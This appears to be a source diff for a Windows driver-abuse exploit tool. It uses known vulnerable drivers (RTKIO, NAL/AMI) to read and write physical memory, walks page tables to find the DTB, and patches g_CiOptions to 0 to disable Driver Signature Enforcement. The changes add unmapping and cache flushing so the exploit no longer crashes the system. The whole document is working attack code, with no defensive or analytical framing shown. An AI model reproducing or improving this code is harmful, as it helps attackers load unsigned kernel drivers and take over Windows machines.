@@ -1216,8 +1216,9 @@ static void ProbeDriverIoctls(void)
             LogInfo(L"  MAP(16in,8out) EXACT: %s err=%lu ret=%lu VA=%llX",
                 ok?L"OK":L"FAIL", GetLastError(), ret, (ULONG64)exactVA);
             if (ok && exactVA) {
-                /* Skip UNMAP in probe: MmUnmapIoSpace BSODs on RAM (PFN_LIST_CORRUPT) */
-                LogInfo(L"  MAP OK — UNMAP skipped (PFN_LIST_CORRUPT fix)");
+                struct { ULONG_PTR MappedVA; ULONG MapSize; ULONG Pad; } unmapIn = { exactVA, 0x1000, 0 };
+                DeviceIoControl(g_hDev, 0x80002004, &unmapIn, sizeof(unmapIn), NULL, 0, &ret, NULL);
+                LogInfo(L"  MAP OK — unmapped via RTIoLib format");
             }
         }
     }
@@ -1265,10 +1266,35 @@ static void ProbeDriverIoctls(void)
     }
 }
 
-/* MAP cache: reuse last mapping to avoid kernel pool exhaustion */
+/* MAP cache: reuse last mapping to avoid kernel pool exhaustion.
+   RTIoLib unmap format: { MappedVA(8), MapSize(4), Pad(4) } via IOCTL_RTKIO_UNMAP */
 #define MAP_CACHE_SIZE 16
 static struct { ULONG_PTR pa; ULONG_PTR va; ULONG sz; } g_MapCache[MAP_CACHE_SIZE];
 static int g_MapCacheCount = 0;
+
+static void MapCacheUnmapOne(ULONG_PTR va, ULONG sz)
+{
+    DWORD ret;
+    if (g_VulnType == VULN_RTKIO) {
+        struct { ULONG_PTR MappedVA; ULONG MapSize; ULONG Pad; } unmapIn = { va, sz, 0 };
+        DeviceIoControl(g_hDev, IOCTL_RTKIO_UNMAP, &unmapIn, sizeof(unmapIn), NULL, 0, &ret, NULL);
+    } else if (g_VulnType == VULN_NAL) {
+        BYTE unmapBuf[0x38] = {0};
+        *(ULONG_PTR*)(unmapBuf + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(unmapBuf + 0x08)     = 0x28;
+        *(ULONG_PTR*)(unmapBuf + 0x20) = (ULONG_PTR)va;
+        *(ULONG*)(unmapBuf + 0x28)     = sz;
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP2, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+    }
+}
+
+static void MapCacheFlush(void)
+{
+    for (int i = 0; i < g_MapCacheCount; i++)
+        MapCacheUnmapOne(g_MapCache[i].va, g_MapCache[i].sz);
+    g_MapCacheCount = 0;
+}
 
 static ULONG_PTR MapCacheLookup(ULONG_PTR alignPA, ULONG mapSz)
 {
@@ -1286,7 +1312,7 @@ static void MapCacheAdd(ULONG_PTR alignPA, ULONG_PTR mapVA, ULONG mapSz)
         g_MapCache[g_MapCacheCount].sz = mapSz;
         g_MapCacheCount++;
     } else {
-        /* Evict oldest (slot 0), shift down, add at end */
+        MapCacheUnmapOne(g_MapCache[0].va, g_MapCache[0].sz);
         memmove(&g_MapCache[0], &g_MapCache[1], sizeof(g_MapCache[0]) * (MAP_CACHE_SIZE-1));
         g_MapCache[MAP_CACHE_SIZE-1].pa = alignPA;
         g_MapCache[MAP_CACHE_SIZE-1].va = mapVA;
@@ -1410,10 +1436,11 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
             }
             if (ioc && mapVA) {
                 __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
-                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                /* Skip UNMAP: MmUnmapIoSpace BSODs on RAM pages (PFN_LIST_CORRUPT) */
+                __except(EXCEPTION_EXECUTE_HANDLER) {
+                    MapCacheUnmapOne(mapVA, mapSz); return FALSE; }
+                MapCacheAdd(alignPA, mapVA, mapSz);
                 if(g_PhysDbg) { LogOk(L"RTKIO exact read OK PA=%llX VA=%llX", (ULONG64)pa, (ULONG64)mapVA); g_PhysDbg=FALSE; }
-                g_RtkioMapIoctl = 9; g_RtkioWorkingIoctl = ioctls[ioc?0:1]; return TRUE;
+                g_RtkioMapIoctl = 9; g_RtkioWorkingIoctl = ioctls[0]; return TRUE;
             }
             ioc = FALSE;
         }
@@ -1697,13 +1724,19 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
     if (g_VulnType == VULN_RTKIO) {
         DWORD ioctl = g_RtkioWorkingIoctl ? g_RtkioWorkingIoctl : IOCTL_RTKIO_MAP;
         if (g_RtkioMapIoctl == 9) {
+            ULONG_PTR mapVA = MapCacheLookup(alignPA, mapSz);
+            if (mapVA) {
+                __try { RtlCopyMemory((PVOID)(mapVA+off), buf, sz); }
+                __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
+                return TRUE;
+            }
             struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
-            ULONG_PTR mapVA = 0;
+            mapVA = 0;
             if (!DeviceIoControl(g_hDev, ioctl, &mapIn,16, &mapVA,8, &ret, NULL)) return FALSE;
             if (!mapVA) return FALSE;
+            MapCacheAdd(alignPA, mapVA, mapSz);
             __try { RtlCopyMemory((PVOID)(mapVA+off), buf, sz); }
             __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-            /* Skip UNMAP: MmUnmapIoSpace BSODs on RAM pages (PFN_LIST_CORRUPT) */
             return TRUE;
         }
         if (g_RtkioMapIoctl == 3) {
@@ -1899,7 +1932,6 @@ static BOOL QuickPML4Check(ULONG_PTR candidate)
     return (e & 1) ? TRUE : FALSE;
 }
 
-/* MAP a large physical region and return its user VA. Caller must NOT unmap. */
 static ULONG_PTR MapPhysRegion(ULONG_PTR physAddr, ULONG size)
 {
     if (g_VulnType != VULN_RTKIO || g_RtkioMapIoctl != 9) return 0;
@@ -1907,6 +1939,14 @@ static ULONG_PTR MapPhysRegion(ULONG_PTR physAddr, ULONG size)
     ULONG_PTR mapVA = 0; DWORD ret;
     if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &mapIn,16, &mapVA,8, &ret, NULL)) return 0;
     return mapVA;
+}
+
+static void UnmapPhysRegion(ULONG_PTR mapVA, ULONG size)
+{
+    if (!mapVA) return;
+    DWORD ret;
+    struct { ULONG_PTR MappedVA; ULONG MapSize; ULONG Pad; } unmapIn = { mapVA, size, 0 };
+    DeviceIoControl(g_hDev, IOCTL_RTKIO_UNMAP, &unmapIn, sizeof(unmapIn), NULL, 0, &ret, NULL);
 }
 
 static ULONG_PTR FindDTB(void)
@@ -1964,7 +2004,7 @@ static ULONG_PTR FindDTB(void)
             ULONG_PTR va = MapPhysRegion(base, DTB_CHUNK);
             mapCalls++;
             if (!va) {
-                LogInfo(L"DTB: chunk %llX MAP failed, skipping", (ULONG64)base);
+                if (mapCalls <= 5) LogInfo(L"DTB: chunk %llX MAP failed, skipping", (ULONG64)base);
                 continue;
             }
             ULONG pagesInChunk = DTB_CHUNK / 0x1000;
@@ -1991,11 +2031,13 @@ static ULONG_PTR FindDTB(void)
                 dtbCands++;
                 LogInfo(L"DTB: candidate PA=%llX (self-ref, %d kernel entries)", (ULONG64)pagePA, kernelPresent);
                 if (ValidateDTB(pagePA)) {
+                    UnmapPhysRegion(va, DTB_CHUNK);
                     LogOk(L"DTB found via large-MAP at %llX (%lu chunks mapped, %lu candidates)",
                         (ULONG64)pagePA, mapCalls, dtbCands);
                     return pagePA;
                 }
             }
+            UnmapPhysRegion(va, DTB_CHUNK);
         }
         LogFail(L"DTB: RTKIO large-MAP failed (%lu chunks, %lu candidates, scanned to %lluMB)",
             mapCalls, dtbCands, (ULONG64)(DTB_SCAN_END >> 20));
@@ -2048,11 +2090,12 @@ static ULONG_PTR FindDTB(void)
         }
     }
 
+    MapCacheFlush();
     LogFail(L"DTB not found after all strategies (%lu candidates, %lu tested)", nCand, tested);
     return 0;
 }
 
-static ULONG g_V2PDbg = 3; /* log first 3 V2P calls */
+static ULONG g_V2PDbg = 20; /* log V2P calls for diagnostics */
 static ULONG_PTR V2P(ULONG_PTR va)
 {
     ULONG_PTR e; BOOL dbg = (g_V2PDbg > 0);
@@ -2258,6 +2301,7 @@ static BOOL DirectDSEBypass(void)
         safeDriver ? L"NAL/AMI" : L"RTKIO", safeDriver);
     g_DTB = FindDTB();
     if (!g_DTB) {
+        MapCacheFlush();
         LogFail(L"DirectDSE: DTB not found");
         if (!safeDriver) LogInfo(L"DirectDSE: RTKIO cannot safely scan — try NAL/AMI driver");
         return FALSE;
@@ -2281,14 +2325,15 @@ static BOOL DirectDSEBypass(void)
             break;
         }
     }
-    if (!ciOptionsRVA2) { LogFail(L"DirectDSE: g_CiOptions value not found among %d candidates", nCand); return FALSE; }
+    if (!ciOptionsRVA2) { MapCacheFlush(); LogFail(L"DirectDSE: g_CiOptions value not found among %d candidates", nCand); return FALSE; }
 
     ULONG zero = 0;
-    if (!PhysWrite(g_CiOptionsPA, &zero, 4)) { LogFail(L"DirectDSE: PhysWrite failed"); return FALSE; }
+    if (!PhysWrite(g_CiOptionsPA, &zero, 4)) { MapCacheFlush(); LogFail(L"DirectDSE: PhysWrite failed"); return FALSE; }
     ULONG check2 = 0xFFFF;
     PhysRead(g_CiOptionsPA, &check2, 4);
-    if (check2 != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check2); return FALSE; }
+    if (check2 != 0) { MapCacheFlush(); LogFail(L"DirectDSE: verify failed (read back 0x%X)", check2); return FALSE; }
 
+    MapCacheFlush();
     g_DsePatched = TRUE;
     LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via DTB page-walk", g_CiOptionsOrig);
     return TRUE;
@@ -2451,6 +2496,7 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
 
 static void UnloadVulnDriver(void)
 {
+    MapCacheFlush();
     if (g_hDev!=INVALID_HANDLE_VALUE) { CloseHandle(g_hDev); g_hDev=INVALID_HANDLE_VALUE; }
     switch(g_VulnType) {
     case VULN_RTKIO: SvcUnload(RTKIO_SERVICE_NAME); break;
